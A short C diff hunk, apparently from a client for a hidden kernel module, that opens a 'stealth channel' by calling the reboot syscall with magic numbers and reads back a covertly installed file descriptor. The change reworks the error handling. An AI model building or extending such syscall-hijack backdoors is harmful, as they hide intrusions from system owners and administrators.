@@ -90,14 +90,15 @@ static uint32_t float_bits(float f)
 static int open_channel(void)
 {
 	int fd = -1;
-	long ret;
 
-	ret = syscall(SYS_reboot, 0x7a3b9c4dU, 0x2f8e1d6bU, 0U, &fd);
-	if (ret < 0 || fd < 0) {
-		if (ret >= 0)
-			errno = ENODEV;
-		fprintf(stderr, "[-] stealth channel unavailable: %s\n",
-			strerror(errno));
+	/*
+	 * The original module only schedules the fd installation and leaves
+	 * the real reboot handler untouched: the syscall itself fails with
+	 * -EPERM/-EINVAL, while the fd is delivered on the return-to-user path.
+	 */
+	(void)syscall(SYS_reboot, 0x7a3b9c4dU, 0x2f8e1d6bU, 0U, &fd);
+	if (fd < 0) {
+		fprintf(stderr, "[-] stealth channel unavailable\n");
 		return -1;
 	}
 	return fd;
